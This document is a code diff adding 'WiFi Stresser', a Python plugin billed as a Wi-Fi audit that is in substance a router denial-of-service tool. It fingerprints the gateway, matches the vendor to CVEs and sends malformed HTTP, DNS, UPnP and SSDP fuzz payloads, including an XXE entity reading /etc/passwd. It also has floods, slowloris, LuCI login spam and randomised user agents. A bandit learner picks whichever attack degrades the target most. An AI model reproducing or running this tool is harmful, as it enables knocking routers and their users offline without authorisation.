@@ -1,0 +1,3418 @@
+__id__ = "wifi_stresser"
+__name__ = "WiFi Stresser"
+__version__ = "4.3"
+__author__ = "pixel_floppa"
+__description__ = "Аудит Wi-Fi (АУР v4 windowed, TLS/LuCI/Conntrack/Airtime, Fuzzing)"
+__icon__ = "rounded:wifi_off"
+__library__ = False
+__design_library__ = False
+__dependencies__ = []
+__permissions__ = ["internet", "files", "shell"]
+
+import threading, socket, struct, time, random, json, csv, os, re, math, ssl
+
+try:
+    threading.stack_size(128 * 1024)
+except Exception:
+    pass
+
+HTTP_PATHS = [
+    "/", "/login", "/cgi-bin/luci", "/api/v1/status",
+    "/setup.html", "/index.html", "/status", "/service.cgi",
+    "/rootDesc.xml", "/igd.xml", "/device.xml"
+]
+
+ROUTER_API_PATHS = [
+    "/api/monitoring/status", "/api/device/signal", "/api/device/information",
+    "/api/wlan/handover-setting", "/api/ntwkst/ran-infomation",
+    "/api/security/firewall-switch", "/api/webserver/SesTokInfo",
+    "/api/user/authentication", "/api/lan/HostInfo", "/api/wlan/basic-settings"
+]
+
+COMMON_AUDIT_PORTS = [
+    (80, "HTTP"), (443, "HTTPS"), (53, "DNS"), (8080, "Web-Alt"),
+    (1900, "SSDP/UPnP"), (5000, "UPnP Web"), (5351, "NAT-PMP"),
+    (5353, "mDNS"), (6379, "Redis"), (11211, "Memcached"),
+    (8443, "HTTPS-Alt"), (22, "SSH"), (21, "FTP"), (23, "Telnet")
+]
+
+SCOUT_PORTS = [80, 443, 53, 8080, 1900, 5000, 5351, 5353, 6379, 11211, 8443, 22, 21, 23, 9090]
+
+CVE_DATABASE = {
+    "keenetic": {"patterns": ["Keenetic", "KN-", "NDMS"], "cves": [
+        {"id": "CVE-2022-27131", "desc": "UPnP SOAP AddPortMapping overflow", "vector": "upnp_soap", "severity": "high"},
+        {"id": "CVE-2021-31935", "desc": "NDMS HTTP auth bypass", "vector": "http_fuzz", "severity": "critical"},
+    ]},
+    "tp-link": {"patterns": ["TP-Link", "Archer", "TL-WR"], "cves": [
+        {"id": "CVE-2023-5074", "desc": "HTTP /cgi-bin/login.cgi stack overflow", "vector": "http_fuzz", "severity": "critical"},
+        {"id": "CVE-2022-40539", "desc": "UPnP IGD XML parsing crash", "vector": "upnp_xml", "severity": "high"},
+    ]},
+    "d-link": {"patterns": ["D-Link", "DIR-", "DSL-"], "cves": [
+        {"id": "CVE-2024-0769", "desc": "HNAP SOAP command injection", "vector": "hnap", "severity": "critical"},
+        {"id": "CVE-2023-4522", "desc": "UPnP AddPortMapping overflow", "vector": "upnp_soap", "severity": "high"},
+    ]},
+    "asus": {"patterns": ["ASUS", "RT-", "GT-"], "cves": [
+        {"id": "CVE-2023-29225", "desc": "AiCloud web stack overflow", "vector": "http_fuzz", "severity": "critical"},
+    ]},
+    "mikrotik": {"patterns": ["MikroTik", "RouterOS"], "cves": [
+        {"id": "CVE-2023-30799", "desc": "www unauth file read", "vector": "http_fuzz", "severity": "high"},
+    ]},
+    "openwrt": {"patterns": ["OpenWrt", "LuCI"], "cves": [
+        {"id": "CVE-2023-41101", "desc": "uhttpd path traversal", "vector": "http_fuzz", "severity": "high"},
+        {"id": "CVE-2023-0265", "desc": "LuCI ubus DoS", "vector": "luci_flood", "severity": "medium"},
+    ]},
+    "huawei": {"patterns": ["Huawei", "HG8245", "HG532", "B818"], "cves": [
+        {"id": "CVE-2017-17215", "desc": "HG532 RCE via UPnP", "vector": "upnp_soap", "severity": "critical"},
+        {"id": "CVE-2023-43490", "desc": "API endpoint DoS", "vector": "api_flood", "severity": "high"},
+    ]},
+    "zyxel": {"patterns": ["ZyXEL", "NBG", "VMG"], "cves": [
+        {"id": "CVE-2022-30525", "desc": "ZTP unauth RCE", "vector": "ztp", "severity": "critical"},
+    ]},
+    "netgear": {"patterns": ["NETGEAR", "Netgear", "R7000", "WNDR"], "cves": [
+        {"id": "CVE-2021-40847", "desc": "cloud unauth RCE", "vector": "http_fuzz", "severity": "critical"},
+    ]},
+    "cudy": {"patterns": ["Cudy", "WR1300", "WR2100", "X6"], "cves": [
+        {"id": "CVE-2023-50123", "desc": "5G API DoS via /api/monitoring", "vector": "api_flood", "severity": "high"},
+        {"id": "CVE-2023-50124", "desc": "dnsmasq recursion exhaustion", "vector": "dns_recursive", "severity": "high"},
+    ]}
+}
+
+OLD_HARDWARE_PATTERNS = ["lighttpd", "mini_httpd", "GoAhead", "Boa/", "thttpd", "uhttpd"]
+
+JUNK_PAYLOADS = [os.urandom(size) for size in [128, 256, 512, 768, 1024]]
+AIRTIME_PAYLOAD = os.urandom(800)
+CONNTRACK_PAYLOAD = os.urandom(64)
+
+
+def generate_random_user_agent():
+    android_models = ["SM-S928B", "SM-G998B", "Pixel 8 Pro", "Pixel 9", "23127PN0CG", "Redmi Note 13", "NX769J"]
+    platforms = [
+        ("Windows NT 10.0; Win64; x64", "chrome"),
+        ("Windows NT 10.0; Win64; x64", "firefox"),
+        ("Macintosh; Intel Mac OS X 10_15_7", "chrome"),
+        ("Macintosh; Intel Mac OS X 10_15_7", "safari"),
+        ("X11; Linux x86_64", "chrome"),
+        ("X11; Linux x86_64", "firefox"),
+        (f"Linux; Android {random.randint(11, 15)}; {random.choice(android_models)}", "mobile_chrome"),
+        (f"iPhone; CPU iPhone OS {random.randint(16, 18)}_{random.randint(0, 5)} like Mac OS X", "mobile_safari")
+    ]
+    plat, browser = random.choice(platforms)
+    chrome_ver = f"{random.randint(120, 138)}.0.{random.randint(1000, 6999)}.{random.randint(10, 199)}"
+    firefox_ver = f"{random.randint(120, 136)}.0"
+    safari_ver = f"{random.randint(16, 18)}.{random.randint(0, 5)}"
+    if browser == "chrome":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_ver} Safari/537.36"
+    elif browser == "firefox":
+        return f"Mozilla/5.0 ({plat}; rv:{firefox_ver}) Gecko/20100101 Firefox/{firefox_ver}"
+    elif browser == "safari":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/{safari_ver} Safari/537.36"
+    elif browser == "mobile_chrome":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_ver} Mobile Safari/537.36"
+    elif browser == "mobile_safari":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/{safari_ver} Mobile/15E148 Safari/604.1"
+    return f"Mozilla/5.0 ({plat}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_ver} Safari/537.36"
+
+
+def build_random_dns_query():
+    tx_id = os.urandom(2)
+    flags = b"\x01\x00"
+    qdcount = b"\x00\x01"
+    ancount = b"\x00\x00"
+    nscount = b"\x00\x00"
+    arcount = b"\x00\x00"
+    subdomain = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=8)).encode()
+    tld = random.choice([b"com", b"net", b"org", b"xyz", b"biz"])
+    qname = bytes([len(subdomain)]) + subdomain + bytes([len(tld)]) + tld + b"\x00"
+    qtype = random.choice([b"\x00\x01", b"\x00\x10", b"\x00\xff"])
+    qclass = b"\x00\x01"
+    return tx_id + flags + qdcount + ancount + nscount + arcount + qname + qtype + qclass
+
+
+def build_recursive_dns_query():
+    tx_id = os.urandom(2)
+    flags = b"\x01\x00"
+    qdcount = b"\x00\x01"
+    ancount = b"\x00\x00"
+    nscount = b"\x00\x00"
+    arcount = b"\x00\x00"
+    fake_tlds = [b"zzzzz", b"xxxxx", b"qqqqq", b"wwwww", b"fffff"]
+    subdomain = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=12)).encode()
+    tld = random.choice(fake_tlds)
+    qname = bytes([len(subdomain)]) + subdomain + bytes([len(tld)]) + tld + b"\x00"
+    qtype = b"\x00\x01"
+    qclass = b"\x00\x01"
+    return tx_id + flags + qdcount + ancount + nscount + arcount + qname + qtype + qclass
+
+
+def build_upnp_soap_payload(gateway_ip):
+    soap_body = (
+        '<?xml version="1.0"?>\r\n'
+        '<s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/" s:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">\r\n'
+        '<s:Body>\r\n'
+        '<u:GetStatusInfo xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1">\r\n'
+        '</u:GetStatusInfo>\r\n'
+        '</s:Body>\r\n'
+        '</s:Envelope>\r\n'
+    )
+    req = (
+        f"POST /ctl/IPConn HTTP/1.1\r\n"
+        f"Host: {gateway_ip}:1900\r\n"
+        f"User-Agent: {generate_random_user_agent()}\r\n"
+        f'SOAPAction: "urn:schemas-upnp-org:service:WANIPConnection:1#GetStatusInfo"\r\n'
+        f'Content-Type: text/xml; charset="utf-8"\r\n'
+        f"Content-Length: {len(soap_body)}\r\n"
+        f"Connection: close\r\n\r\n"
+        f"{soap_body}"
+    )
+    return req.encode()
+
+
+def build_5g_api_request(gateway_ip):
+    path = random.choice(ROUTER_API_PATHS)
+    req = (
+        f"GET {path} HTTP/1.1\r\n"
+        f"Host: {gateway_ip}\r\n"
+        f"User-Agent: {generate_random_user_agent()}\r\n"
+        f"Accept: application/json, text/plain, */*\r\n"
+        f"Accept-Language: en-US,en;q=0.9\r\n"
+        f"Connection: close\r\n"
+        f"Cache-Control: no-cache\r\n\r\n"
+    )
+    return req.encode()
+
+
+def build_luci_login_request(gateway_ip):
+    user = "".join(random.choices("abcdefghijklmnopqrstuvwxyz", k=6))
+    passwd = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=10))
+    body = f"username={user}&password={passwd}&redirect="
+    req = (
+        f"POST /cgi-bin/luci HTTP/1.1\r\n"
+        f"Host: {gateway_ip}\r\n"
+        f"User-Agent: {generate_random_user_agent()}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Content-Length: {len(body)}\r\n"
+        f"Connection: close\r\n\r\n"
+        f"{body}"
+    )
+    return req.encode()
+
+
+def build_ssdp_msearch():
+    return (
+        "M-SEARCH * HTTP/1.1\r\n"
+        "HOST: 239.255.255.250:1900\r\n"
+        'MAN: "ssdp:discover"\r\n'
+        "MX: 3\r\n"
+        "ST: ssdp:all\r\n\r\n"
+    ).encode()
+
+
+def build_mdns_query():
+    tx_id = os.urandom(2)
+    flags = b"\x00\x00"
+    qdcount = b"\x00\x01"
+    ancount = b"\x00\x00"
+    nscount = b"\x00\x00"
+    arcount = b"\x00\x00"
+    qname = b"\x09_services\x07_dns-sd\x04_udp\x05local\x00"
+    qtype = b"\x00\x0c"
+    qclass = b"\x00\x01"
+    return tx_id + flags + qdcount + ancount + nscount + arcount + qname + qtype + qclass
+
+
+def build_quic_initial():
+    header = b"\xc3"
+    version = b"\x00\x00\x00\x01"
+    dcid_len = b"\x08"
+    dcid = os.urandom(8)
+    scid_len = b"\x00"
+    token_len = b"\x00"
+    length = b"\x00\x80"
+    payload = os.urandom(128)
+    return header + version + dcid_len + dcid + scid_len + token_len + length + payload
+
+
+def build_malformed_http():
+    v = random.randint(1, 5)
+    if v == 1:
+        return b"GET / HTTP/1.1\r\nHost: x\r\nContent-Length: -1\r\n\r\n"
+    elif v == 2:
+        return b"GET / HTTP/1.1\r\nHost: x\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\n0\r\n\r\n"
+    elif v == 3:
+        return b"GET / HTTP/1.1\r\n" + b"X-" + os.urandom(8000) + b": v\r\n\r\n"
+    elif v == 4:
+        return b"GET /" + os.urandom(4096) + b" HTTP/1.1\r\nHost: x\r\n\r\n"
+    else:
+        return b"XXXXXXXX / HTTP/1.1\r\nHost: \x00\x00\x00\r\n\r\n"
+
+
+def build_malformed_dns():
+    v = random.randint(1, 4)
+    tx_id = os.urandom(2)
+    if v == 1:
+        return tx_id + b"\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00"
+    elif v == 2:
+        return tx_id + b"\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + b"\x40" + os.urandom(64) + b"\x00\x00\x01\x00\x01"
+    elif v == 3:
+        return tx_id + b"\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x00"
+    else:
+        return tx_id + os.urandom(200)
+
+
+def build_malformed_upnp():
+    v = random.randint(1, 4)
+    if v == 1:
+        body = '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/"><s:Body>&xxe;</s:Body></s:Envelope>'
+    elif v == 2:
+        body = '<?xml version="1.0"?><s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/"><' + "A" * 4000 + '></s:Envelope>'
+    elif v == 3:
+        body = '<?xml version="1.0"?><s:Envelope><s:Body><u:X xmlns:u="urn:x"><Y>' + "Z" * 8000 + '</Y></u:X></s:Body></s:Envelope>'
+    else:
+        body = "NOT_XML_AT_ALL_" + os.urandom(1000).hex()
+    return (f"POST / HTTP/1.1\r\nHost: x:1900\r\n"
+            f'SOAPAction: "urn:x#Y"\r\n'
+            f"Content-Type: text/xml\r\n"
+            f"Content-Length: {len(body)}\r\n\r\n{body}").encode()
+
+
+def build_malformed_ssdp():
+    v = random.randint(1, 3)
+    if v == 1:
+        return b"M-SEARCH * HTTP/1.1\r\nHOST: 239.255.255.250:1900\r\n" + b"X: " + os.urandom(6000) + b"\r\n\r\n"
+    elif v == 2:
+        return b"NOTIFY * HTTP/1.1\r\n" + os.urandom(3000) + b"\r\n\r\n"
+    else:
+        return b"\x00\x00\x00" + os.urandom(500)
+
+
+class FingerprintEngine:
+    @staticmethod
+    def probe_http(host, port, timeout=1.5):
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(timeout)
+            s.connect((host, port))
+            if port in [443, 8443]:
+                ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+                s = ctx.wrap_socket(s)
+            s.sendall(b"GET / HTTP/1.0\r\nHost: " + host.encode() + b"\r\nUser-Agent: Mozilla/5.0\r\n\r\n")
+            resp = b""
+            try:
+                while True:
+                    chunk = s.recv(4096)
+                    if not chunk:
+                        break
+                    resp += chunk
+                    if len(resp) > 8192:
+                        break
+            except socket.timeout:
+                pass
+            s.close()
+            text = resp.decode('utf-8', errors='ignore')
+            server_header = ""
+            for line in text.split('\r\n'):
+                if line.lower().startswith('server:'):
+                    server_header = line.split(':', 1)[1].strip()
+                    break
+            m = re.search(r'<title[^>]*>([^<]+)</title>', text, re.IGNORECASE)
+            title = m.group(1).strip() if m else ""
+            return {"port": port, "server": server_header, "response_size": len(resp), "title": title, "raw_sample": text[:2000]}
+        except Exception:
+            return None
+
+    @staticmethod
+    def probe_ssh(host, port=22, timeout=1.5):
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(timeout)
+            s.connect((host, port))
+            banner = s.recv(1024)
+            s.close()
+            return {"port": port, "banner": banner.decode('utf-8', errors='ignore').strip()}
+        except Exception:
+            return None
+
+    @staticmethod
+    def probe_upnp(host, timeout=2.0):
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM, socket.IPPROTO_UDP)
+            s.settimeout(timeout)
+            s.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 2)
+            s.sendto(build_ssdp_msearch(), ("239.255.255.250", 1900))
+            responses = []
+            try:
+                while True:
+                    data, _ = s.recvfrom(4096)
+                    responses.append(data.decode('utf-8', errors='ignore'))
+            except socket.timeout:
+                pass
+            s.close()
+            combined = "\n".join(responses)
+            server_info = ""
+            for line in combined.split('\n'):
+                if line.lower().startswith('server:'):
+                    server_info = line.split(':', 1)[1].strip()
+                    break
+            return {"responses": len(responses), "server": server_info, "sample": combined[:1500]}
+        except Exception:
+            return None
+
+    @staticmethod
+    def detect_old_hardware(server_header):
+        if not server_header:
+            return False
+        server_lower = server_header.lower()
+        for pattern in OLD_HARDWARE_PATTERNS:
+            if pattern in server_lower:
+                return True
+        return False
+
+    @staticmethod
+    def match_cve(fp):
+        all_text = ""
+        if fp.get("http"):
+            all_text += fp["http"].get("server", "") + " " + fp["http"].get("title", "") + " " + fp["http"].get("raw_sample", "") + " "
+        if fp.get("ssh"):
+            all_text += fp["ssh"].get("banner", "") + " "
+        if fp.get("upnp"):
+            all_text += fp["upnp"].get("server", "") + " " + fp["upnp"].get("sample", "") + " "
+        matches = []
+        detected_vendor = None
+        detected_model = None
+        for vendor, info in CVE_DATABASE.items():
+            for pattern in info["patterns"]:
+                if pattern.lower() in all_text.lower():
+                    detected_vendor = vendor
+                    detected_model = pattern
+                    for cve in info["cves"]:
+                        matches.append({"vendor": vendor, "model": pattern, **cve})
+                    break
+            if detected_vendor:
+                break
+        return {"vendor": detected_vendor, "model": detected_model, "vulnerabilities": matches}
+
+    @staticmethod
+    def recommend_vectors(cve_matches):
+        weights = {"http_fuzz": 0.0, "upnp_soap": 0.0, "upnp_xml": 0.0, "ssdp": 0.0, "dns_fuzz": 0.0,
+                   "api_flood": 0.0, "dns_recursive": 0.0, "ubus": 0.0, "luci_flood": 0.0}
+        for v in cve_matches.get("vulnerabilities", []):
+            vec = v.get("vector", "")
+            sev = v.get("severity", "low")
+            w = {"critical": 1.0, "high": 0.8, "medium": 0.5, "low": 0.2}.get(sev, 0.3)
+            if vec in weights:
+                weights[vec] = max(weights[vec], w)
+        return weights
+
+
+class UCB1Bandit:
+    def __init__(self, arms, cve_weights=None):
+        self.arms = arms
+        self.arm_counts = {a: 0 for a in arms}
+        self.arm_rewards = {a: [] for a in arms}
+        self.total_pulls = 0
+        self.best_avg = -1.0
+        self.best_arm = None
+        self.cve_weights = cve_weights or {}
+
+    def update(self, arm, reward):
+        if arm not in self.arm_counts:
+            return
+        self.arm_counts[arm] += 1
+        self.arm_rewards[arm].append(reward)
+        self.total_pulls += 1
+        avg = sum(self.arm_rewards[arm]) / len(self.arm_rewards[arm])
+        if avg > self.best_avg:
+            self.best_avg = avg
+            self.best_arm = arm
+
+    def mean(self, arm):
+        if not self.arm_rewards.get(arm):
+            return 0.0
+        return sum(self.arm_rewards[arm]) / len(self.arm_rewards[arm])
+
+    def get_best_arm(self):
+        best = None
+        best_avg = -float('inf')
+        for arm in self.arms:
+            if not self.arm_rewards[arm]:
+                continue
+            avg = self.mean(arm)
+            if avg > best_avg:
+                best_avg = avg
+                best = arm
+        return best if best else self.arms[0]
+
+    def get_arm_stats(self):
+        stats = []
+        for arm in self.arms:
+            n = self.arm_counts[arm]
+            stats.append({"arm": arm, "pulls": n, "avg_reward": round(self.mean(arm), 3),
+                          "last_reward": round(self.arm_rewards[arm][-1], 3) if self.arm_rewards[arm] else 0.0})
+        stats.sort(key=lambda x: x["avg_reward"], reverse=True)
+        return stats
+
+
+class WiFiStresser(BasePlugin):
+    def on_plugin_load(self):
+        self.add_module(
+            title="WiFi Stresser",
+            description="L4/L7/L2/UPnP/DNS/5G/TLS/Conntrack + АУР v4 аудит",
+            icon="wifi_off",
+            screen="main",
+            section="PLUGINS"
+        )
+        self.api.registerSettings(
+            "WiFi Stresser",
+            json.dumps([
+                {"type": "slider", "key": "udp_threads", "title": "UDP потоки",
+                 "min": 16, "max": 1024, "default": 256, "steps": 1008},
+                {"type": "slider", "key": "tcp_threads", "title": "TCP потоки",
+                 "min": 4, "max": 128, "default": 32, "steps": 124},
+                {"type": "switch", "key": "throttle_ignore",
+                 "title": "Игнорировать троттлинг",
+                 "subtitle": "Turbo-режим отправки без микропауз",
+                 "default": False},
+                {"type": "nav", "title": "Multi-Router Benchmark",
+                 "icon": "compare", "screen": "benchmark_list"},
+                {"type": "nav", "title": "Редактор пресетов",
+                 "icon": "edit", "screen": "preset_editor"}
+            ]),
+            10
+        )
+        self._cache_privileges()
+        self._load_custom_presets()
+        self._load_benchmark_routers()
+        self.running = False
+        self.stop_flag = False
+        self.threads = []
+        self.sockets = []
+        self.sockets_lock = threading.Lock()
+        self.stats_lock = threading.Lock()
+        self.error_lock = threading.Lock()
+        self.stats = self._fresh_stats()
+        self.pps = 0
+        self.peak_pps = 0
+        self.time_left = 0
+        self.ping_status = "Нажмите «Пинг» для проверки соединения"
+        self._is_pinging = False
+        self._is_scanning_ports = False
+        self._is_fingerprinting = False
+        self._last_l2_time = 0.0
+        self.vitality_status = "Ожидание запуска теста"
+        self.generated_report_text = ""
+        self.scan_results = []
+        self.logs = []
+        self.logs_lock = threading.Lock()
+        self.fingerprint_data = {}
+        self.cve_matches = {"vendor": None, "model": None, "vulnerabilities": []}
+        self.cve_vector_weights = {}
+        self.is_old_hardware = False
+        self.smart_ml = bool(self.get_setting("smart_ml", False))
+        self.enable_fuzzing = bool(self.get_setting("enable_fuzzing", True))
+        self.scout_phase = False
+        self.scout_results = {}
+        self.scout_progress = 0.0
+        self.baseline_svc = {}
+        self.baseline_dns = 15.0
+        self.bandit = None
+        self.current_arm = None
+        self.locked_arm = None
+        self.arm_order = []
+        self.rr_index = 0
+        self.first_pass_done = False
+        self.last_latency_ms = 1000.0
+        self.last_success_rate = 0.0
+        self.recent_errors = 0
+        self.recent_successes = 0
+        self.switches_count = 0
+        self._resource_errors_flag = False
+        # windowed per-arm metrics
+        self.win_lock = threading.Lock()
+        self.win_arm = None
+        self.win_svc = []
+        self.win_dns = []
+        self.win_fail = 0
+        self.win_total = 0
+        self.benchmark_running = False
+        self.benchmark_results = {}
+        self.gateway = self.get_setting("gateway", "192.168.1.1")
+        self.port = int(self.get_setting("port", 80))
+        self.udp_threads = int(self.get_setting("udp_threads", 256))
+        self.tcp_threads = int(self.get_setting("tcp_threads", 32))
+        self.duration = int(self.get_setting("duration", 60))
+        self.method = self.get_setting("method", "UDP")
+        self.active_preset = self.get_setting("active_preset", "Custom")
+        self.throttle_ignore = bool(self.get_setting("throttle_ignore", False))
+        self.bypass_mode = bool(self.get_setting("bypass_mode", False))
+        self.mixed_udp = self.get_setting("mixed_udp", True)
+        self.mixed_connect = self.get_setting("mixed_connect", True)
+        self.mixed_http = self.get_setting("mixed_http", True)
+        self.mixed_hold = self.get_setting("mixed_hold", True)
+        self.mixed_slowloris = self.get_setting("mixed_slowloris", True)
+        self.mixed_slowbody = self.get_setting("mixed_slowbody", True)
+        self.mixed_upnp = self.get_setting("mixed_upnp", True)
+        self.mixed_dns = self.get_setting("mixed_dns", True)
+        self.mixed_l2 = self.get_setting("mixed_l2", True)
+        self.mixed_syn = self.get_setting("mixed_syn", True)
+        self.mixed_icmp = self.get_setting("mixed_icmp", True)
+        self.mixed_mdns = self.get_setting("mixed_mdns", True)
+        self.mixed_ssdp = self.get_setting("mixed_ssdp", True)
+        self.mixed_quic = self.get_setting("mixed_quic", True)
+        self.mixed_api = self.get_setting("mixed_api", True)
+        self.mixed_tls = self.get_setting("mixed_tls", True)
+        self.mixed_luci = self.get_setting("mixed_luci", True)
+        self.mixed_ct = self.get_setting("mixed_ct", True)
+        self.mixed_air = self.get_setting("mixed_air", True)
+        self._init_auto_gateway()
+
+    def _fresh_stats(self):
+        return {"http": 0, "connect": 0, "hold": 0, "udp": 0, "upnp": 0, "dns": 0, "l2": 0,
+                "syn": 0, "icmp": 0, "mdns": 0, "ssdp": 0, "quic": 0, "fuzz": 0, "api": 0,
+                "tls": 0, "luci": 0, "ct": 0, "air": 0, "errors": 0}
+
+    def _load_custom_presets(self):
+        try:
+            self.custom_presets = json.loads(self.get_setting("custom_presets", "[]"))
+        except Exception:
+            self.custom_presets = []
+
+    def _save_custom_presets(self):
+        self.set_setting("custom_presets", json.dumps(self.custom_presets))
+
+    def _load_benchmark_routers(self):
+        try:
+            self.benchmark_routers = json.loads(self.get_setting("benchmark_routers", "[]"))
+        except Exception:
+            self.benchmark_routers = []
+
+    def _save_benchmark_routers(self):
+        self.set_setting("benchmark_routers", json.dumps(self.benchmark_routers))
+
+    def _cache_privileges(self):
+        root_ok = False
+        try:
+            res = self.root("id")
+            if res:
+                res_str = str(res).strip().lower()
+                if not ("denied" in res_str or "error" in res_str or "not found" in res_str):
+                    root_ok = ("uid=0(" in res_str) or res_str.startswith("uid=0")
+        except Exception:
+            pass
+        self._cached_root = root_ok
+        shizuku_ok = False
+        try:
+            res = self.shizuku("id")
+            if res:
+                res_str = str(res).strip().lower()
+                if not ("denied" in res_str or "error" in res_str or "not found" in res_str or "exception" in res_str):
+                    shizuku_ok = ("uid=2000(" in res_str) or res_str.startswith("uid=2000") or ("uid=0(" in res_str) or res_str.startswith("uid=0")
+        except Exception:
+            pass
+        self._cached_shizuku = shizuku_ok
+
+    @property
+    def has_root(self):
+        return self._cached_root
+
+    @property
+    def has_shizuku(self):
+        return self._cached_shizuku
+
+    def _log(self, text, level="INFO"):
+        icons = {"INFO": "ℹ️", "WARN": "⚠️", "ERR": "❌", "OK": "✅", "HEALTH": "🩺",
+                 "BYPASS": "⚡", "SCAN": "🔍", "ML": "🧠", "SCOUT": "🎯", "SWITCH": "🔄",
+                 "FP": "🔎", "CVE": "💀", "BENCH": "📊", "FUZZ": "💥", "OLD": "👴",
+                 "5G": "📡", "LOCK": "🔒"}
+        prefix = icons.get(level, "🔹")
+        entry = f"[{time.strftime('%H:%M:%S')}] {prefix} {text}"
+        with self.logs_lock:
+            self.logs.append(entry)
+            if len(self.logs) > 60:
+                self.logs.pop(0)
+
+    def _clear_logs(self):
+        with self.logs_lock:
+            self.logs.clear()
+        self.refresh()
+
+    def _record_error(self, method_name, error):
+        err_str = str(error)
+        err_type = type(error).__name__
+        with self.error_lock:
+            self.recent_errors += 1
+        if "ECONNREFUSED" in err_str or "Connection refused" in err_str:
+            detail = f"{method_name}: RST"
+        elif "ETIMEDOUT" in err_str or "timed out" in err_str:
+            detail = f"{method_name}: Таймаут (шлюз перегружен)"
+        elif "ENETUNREACH" in err_str or "Network is unreachable" in err_str:
+            detail = f"{method_name}: Сеть недоступна"
+        elif "EMFILE" in err_str or "Too many open files" in err_str:
+            detail = f"{method_name}: Лимит дескрипторов ОС"
+            self._resource_errors_flag = True
+        elif "ENOBUFS" in err_str or "No buffer space" in err_str:
+            detail = f"{method_name}: Буфер сети заполнен"
+            self._resource_errors_flag = True
+        elif "EPIPE" in err_str or "Broken pipe" in err_str:
+            detail = f"{method_name}: Соединение разорвано"
+        else:
+            detail = f"{method_name}: {err_type} ({err_str[:30]})"
+        self._log(detail, "ERR")
+
+    def _record_success(self):
+        with self.error_lock:
+            self.recent_successes += 1
+
+    def _safe_close_socket(self, sock):
+        if not sock:
+            return
+        try:
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
+        except Exception:
+            pass
+        try:
+            sock.close()
+        except Exception:
+            pass
+
+    def _boost_socket(self, sock):
+        try:
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1024 * 1024)
+        except Exception:
+            pass
+
+    # =====================================================================
+    # WINDOWED METRICS: замер деградации сервиса во время активной руки
+    # =====================================================================
+
+    def _reset_window(self, arm):
+        with self.win_lock:
+            self.win_arm = arm
+            self.win_svc = []
+            self.win_dns = []
+            self.win_fail = 0
+            self.win_total = 0
+
+    def _probe_service(self):
+        """HTTP GET timing к атакуемому сервису + DNS timing. Пишет в окно."""
+        host = self.gateway.strip()
+        port = self.port if self.port > 0 else 80
+        svc_lat = None
+        try:
+            t0 = time.time()
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.0)
+            s.connect((host, port))
+            s.sendall(b"GET / HTTP/1.0\r\nHost: " + host.encode() + b"\r\n\r\n")
+            s.recv(64)
+            self._safe_close_socket(s)
+            svc_lat = (time.time() - t0) * 1000
+        except Exception:
+            svc_lat = None
+        dns_lat = None
+        try:
+            t0 = time.time()
+            d = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            d.settimeout(1.0)
+            d.sendto(build_random_dns_query(), (host, 53))
+            d.recv(512)
+            d.close()
+            dns_lat = (time.time() - t0) * 1000
+        except Exception:
+            dns_lat = None
+        with self.win_lock:
+            self.win_total += 1
+            if svc_lat is not None:
+                self.win_svc.append(svc_lat)
+                self.last_latency_ms = svc_lat
+                self.last_success_rate = 1.0
+            else:
+                self.win_fail += 1
+                self.last_latency_ms = 1000.0
+                self.last_success_rate = 0.0
+            if dns_lat is not None:
+                self.win_dns.append(dns_lat)
+
+    def _finalize_window(self):
+        """Считает reward окна активной руки через деградацию против baseline."""
+        with self.win_lock:
+            arm = self.win_arm
+            svc = list(self.win_svc)
+            dns = list(self.win_dns)
+            fail = self.win_fail
+            total = self.win_total
+        if arm is None or total == 0:
+            return 0.0
+        base_svc = self.baseline_svc.get(self.port if self.port > 0 else 80, 25.0)
+        base_dns = max(self.baseline_dns, 5.0)
+        fail_rate = fail / float(total)
+        if svc:
+            svc_lat = sum(svc) / len(svc)
+            svc_deg = min(svc_lat / max(base_svc, 1.0), 6.0)
+        else:
+            svc_deg = 6.0
+        if dns:
+            dns_lat = sum(dns) / len(dns)
+            dns_deg = min(dns_lat / base_dns, 6.0)
+        else:
+            dns_deg = 4.0
+        svc_score = min(max(svc_deg - 1.0, 0.0) / 3.0, 1.0)
+        dns_score = min(max(dns_deg - 1.0, 0.0) / 3.0, 1.0)
+        reward = 0.45 * svc_score + 0.20 * dns_score + 0.35 * fail_rate
+        if fail_rate >= 0.99:
+            reward = 1.0
+        reward = max(0.0, min(1.0, reward))
+        self.bandit.update(arm, reward)
+        self._log(f"🧠 окно {arm[0]}/{arm[1]}: svc_deg={svc_deg:.1f}x dns_deg={dns_deg:.1f}x fail={fail_rate*100:.0f}% → reward={reward:.3f}", "ML")
+        return reward
+
